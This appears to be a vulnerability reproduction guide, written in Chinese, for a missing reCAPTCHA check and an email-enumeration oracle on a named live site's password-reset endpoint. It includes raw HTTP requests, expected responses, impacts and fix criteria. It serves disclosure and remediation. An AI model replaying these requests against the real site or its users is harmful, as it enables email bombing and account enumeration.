@@ -1,0 +1,62 @@
+# cardcookie.com /forgot-password 未校验 reCAPTCHA（复现手册）
+
+## 前置条件
+- 目标 https://cardcookie.com 可达；匿名态，无需 Cookie / Token / 有效会话。
+- 一个自控可收信邮箱（api.mail.tm 之类）用于验证邮件真实发出。
+- 执行机若有系统代理，curl 加 `--noproxy '*'`（代理错误页会伪装成"成功/失败"污染判定）。
+
+## 请求 1：证明服务端未校验 reCAPTCHA
+```
+POST /forgot-password?x=abc123 HTTP/1.1
+Host: cardcookie.com
+Content-Type: application/x-www-form-urlencoded
+
+email=<self_owned_email>
+```
+关键点：**请求体只有 email，没有 g-recaptcha-response，也没有任何 sitekey 头**。
+成立回显：
+```
+HTTP/1.1 200 OK
+...
+We sent an email to <email> with a link to change your password
+```
+
+## 请求 2：证明邮件真实发出且令牌可用
+收件箱（mail.tm / 自建 MX）应收到：
+```
+https://cardcookie.com/reset-password?password-reset-token=<REDACTED>
+```
+随后改密：
+```
+POST /reset-password HTTP/1.1
+Host: cardcookie.com
+Content-Type: application/x-www-form-urlencoded
+
+password-reset-token=<REDACTED>&password=<new>&password-confirm=<new>
+```
+成立回显：`Success: You have successfully changed your password`
+
+## 请求 3：对照 —— 同站 /signin 强制 reCAPTCHA
+```
+POST /signin HTTP/1.1
+Host: cardcookie.com
+Content-Type: application/x-www-form-urlencoded
+
+email=<anything>&password=<anything>
+```
+回显：`Error: Please complete the reCaptcha`
+⇒ 站点确实启用了 reCAPTCHA，缺失校验只发生在 /forgot-password 这一个端点。
+
+## 请求 4：邮箱存在性 oracle（配合上面的未校验做成枚举）
+同一端点，响应二选一：
+- 已注册：`We sent an email to <email> with a link to change your password`（并真实发信）
+- 未注册：`couldn't find a user with that email`
+
+## 影响
+1. 匿名者可无限制触发重置邮件 → 对任意邮箱批量发信骚扰、消耗发信配额、邮件轰炸。
+2. 结合请求 4 的差异回显做账号枚举（哪些邮箱是本站用户）。
+3. 削弱本站对自动化密码重置/撞库后重置链路的防护；配合已泄露/弱口令邮箱时可无交互完成改密。
+4. 需注意：本端点只证明"缺校验 + 可枚举 + 可发信"，不含绕过令牌强度；重置令牌本身是 UUID v4，无法离线预测。
+
+## 修复判据（自查用）
+服务端必须校验 g-recaptcha-response（含 siteverify 调用与失败分支），并对同一 IP/邮箱做速率限制与统一回显（无论邮箱是否存在都返回同一句文案）。
